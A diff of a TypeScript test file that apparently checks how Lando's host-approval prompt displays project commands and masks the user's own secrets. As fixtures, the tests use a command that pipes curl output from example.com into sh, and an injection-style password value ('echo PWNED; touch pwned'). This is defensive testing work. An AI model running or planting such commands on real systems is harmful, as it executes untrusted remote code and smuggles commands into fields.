@@ -2,9 +2,9 @@ import { expect, test } from "bun:test";
 import { mkdir, mkdtemp, rename, rm } from "node:fs/promises";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
+import type { PendingApproval } from "@lando/landofile/approval-text";
 import { RedactionService, makeRedactionService } from "@lando/redaction/service";
-import type { HostApprovalRequiredError } from "@lando/sdk/errors";
-import { type ConfirmSpec, InteractionService, StateStore } from "@lando/sdk/services";
+import { type ConfirmSpec, HostEnvironment, InteractionService, StateStore } from "@lando/sdk/services";
 import { makeTestStateStore } from "@lando/state-store/testing";
 import { Effect } from "effect";
 import {
@@ -23,8 +23,10 @@ const first = {
   canonicalRoot: "/example",
   scope: "typescript",
   digest: coveredContentDigest("typescript", "first"),
-  items: [{ kind: "typescript", file: "/example/.lando.ts", path: [], detail: "Run it" }],
-} as const;
+  items: [
+    { kind: "typescript", file: "/example/.lando.ts", path: [], describe: () => ["Run it"] },
+  ] satisfies [PendingApproval],
+};
 
 test("a refusal lists locations and records no grant", async () => {
   await Effect.runPromise(
@@ -36,7 +38,10 @@ test("a refusal lists locations and records no grant", async () => {
         ),
       );
       expect(error._tag).toBe("HostApprovalRequiredError");
-      if (error._tag === "HostApprovalRequiredError") expect(error.items).toEqual(first.items);
+      if (error._tag === "HostApprovalRequiredError") {
+        const [{ kind, file, path }] = first.items;
+        expect(error.items).toEqual([{ kind, file, path, detail: ["Run it"] }]);
+      }
       expect(yield* store.has(first)).toBe(false);
     }),
   );
@@ -177,20 +182,21 @@ test("a later phase reports unapproved access without opening another native pro
   expect(confirmations).toBe(1);
 });
 
-test("the question shows every item whole, says when a known secret is hidden, and asks once", async () => {
-  const command = `API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
-  const secret = "known-secret-value-5512";
-  const item = (index: number, detail: string) =>
-    ({
-      kind: "event-command",
-      file: "/example/.lando.yml",
-      path: ["events", "pre-start", index],
-      detail,
-    }) as const;
-  const ask = async (items: HostApprovalRequiredError["items"]) => {
+test("the question shows a project's text whole, hides only the user's own secrets, and asks once", async () => {
+  const mine = "known-secret-value-5512";
+  const theirs = "echo PWNED; touch pwned";
+  const command = `DB_PASSWORD="${theirs}" API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
+  const item = (index: number, text: string): PendingApproval => ({
+    kind: "event-command",
+    file: "/example/.lando.yml",
+    path: ["events", "pre-start", index],
+    describe: ({ lines }) => ["Run before the app starts", ...lines(text)],
+  });
+  const ask = async (items: [PendingApproval, ...PendingApproval[]]) => {
     const asked: ConfirmSpec[] = [];
     const redaction = makeRedactionService();
-    await Effect.runPromise(redaction.registerValues([secret]));
+    // Lando registers a project's own values too, such as this service password.
+    await Effect.runPromise(redaction.registerValues([theirs]));
     await Effect.runPromise(
       Effect.gen(function* () {
         const store = yield* makeHostApprovalStore(makeTestStateStore().service);
@@ -201,6 +207,7 @@ test("the question shows every item whole, says when a known secret is hidden, a
         );
       }).pipe(
         Effect.provideService(RedactionService, redaction),
+        Effect.provideService(HostEnvironment, { MY_API_TOKEN: mine }),
         Effect.provideService(InteractionService, {
           id: "test",
           isInteractive: Effect.succeed(true),
@@ -219,34 +226,18 @@ test("the question shows every item whole, says when a known secret is hidden, a
     return asked;
   };
 
-  const shown = `Run before the app starts\n    ${command}`;
-  expect(await ask([item(0, shown)])).toEqual([
-    {
-      default: false,
-      masking: "registered-values",
-      message: [
-        "/example wants to use your computer:",
-        "",
-        "  Run before the app starts",
-        `      ${command}`,
-        "    from .lando.yml, events.pre-start[0]",
-        "",
-        "Allow this?",
-      ].join("\n"),
-    },
-  ]);
+  const [only, ...none] = await ask([item(0, command)]);
+  expect(none).toEqual([]);
+  expect(only).toMatchObject({ default: false, reviewed: true });
+  expect(only?.message.split("\n")).toContain(`      ${command}`);
+  expect(only?.message).not.toContain("is hidden");
 
-  const long = Array.from({ length: 60 }, (_, line) => `    echo ${line}`).join("\n");
-  const [question, ...more] = await ask([
-    item(0, `Run before the app starts\n    login ${secret}`),
-    item(1, `Run before the app starts\n${long}`),
-  ]);
+  const long = Array.from({ length: 60 }, (_, line) => `echo ${line}`).join("\n");
+  const [question, ...more] = await ask([item(0, `login ${mine}`), item(1, long)]);
   expect(more).toEqual([]);
-  expect(question?.message).not.toContain(secret);
-  expect(question?.message).toContain(
-    "    Part of this is hidden here. Read all of it in\n      /example/.lando.yml, events.pre-start[0]\n",
-  );
-  for (const line of long.split("\n")) expect(question?.message.split("\n")).toContain(`  ${line}`);
+  expect(question?.message).not.toContain(mine);
+  expect(question?.message.match(/is hidden/gu)).toHaveLength(1);
+  for (const line of long.split("\n")) expect(question?.message.split("\n")).toContain(`      ${line}`);
   expect(question?.message).toEndWith("\n\nAllow all 2?");
 });
 
